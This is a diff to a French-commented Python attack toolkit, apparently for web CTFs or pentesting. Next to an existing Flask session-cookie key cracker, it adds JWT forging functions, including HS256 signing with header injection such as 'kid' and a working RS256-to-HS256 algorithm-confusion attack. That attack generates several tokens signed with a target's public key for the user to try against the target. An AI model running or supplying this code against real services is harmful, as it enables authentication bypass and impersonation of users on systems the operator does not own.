@@ -118,3 +118,41 @@ def crack(cookie: str, words: list[str]) -> dict:
     return {"found": False, "essais": tested,
             "verdict": f"Aucune des {tested} clés testées ne valide ce cookie. Essaie une vraie "
                        "wordlist (rockyou), ou une liste de clés Flask connues."}
+
+
+# ── JWT : confusion d'algorithme et forge HS256 ─────────────────────────
+def _jwt_b64(obj) -> str:
+    raw = json.dumps(obj, separators=(",", ":")).encode() if not isinstance(obj, (bytes, str)) else (
+        obj.encode() if isinstance(obj, str) else obj)
+    return urlsafe_b64encode(raw).rstrip(b"=").decode()
+
+
+def jwt_sign_hs256(payload: dict, secret: bytes, extra_header: dict | None = None) -> str:
+    """Forge un JWT signé en HS256 avec `secret` (octets). `extra_header`
+    ajoute/écrase des champs d'en-tête (ex: kid pour une injection)."""
+    header = {"alg": "HS256", "typ": "JWT"}
+    if extra_header:
+        header.update(extra_header)
+    signing_input = f"{_jwt_b64(header)}.{_jwt_b64(payload)}".encode()
+    sig = hmac.new(secret, signing_input, hashlib.sha256).digest()
+    return signing_input.decode() + "." + _b64e(sig)
+
+
+def jwt_confusion_rs_to_hs(payload: dict, public_key_pem: str) -> dict:
+    """Confusion d'algorithme RS256 -> HS256 : le serveur vérifie en RS256
+    avec sa clé PUBLIQUE ; si on lui envoie un token HS256 signé avec cette
+    même clé publique (que tout le monde connaît), une implémentation naïve
+    l'accepte. Comme les bibliothèques passent la clé différemment, on
+    renvoie plusieurs variantes à essayer."""
+    pem = public_key_pem.strip()
+    variants = {
+        "pem_avec_saut_final": (pem + "\n").encode(),
+        "pem_sans_saut_final": pem.encode(),
+        "pem_avec_crlf": (pem.replace("\n", "\r\n") + "\r\n").encode(),
+    }
+    tokens = {name: jwt_sign_hs256(payload, secret) for name, secret in variants.items()}
+    return {
+        "verdict": "Plusieurs variantes selon la façon dont la cible charge sa clé publique : "
+                   "essaie-les dans l'ordre. La plus courante est « pem_avec_saut_final ».",
+        "tokens": tokens,
+    }
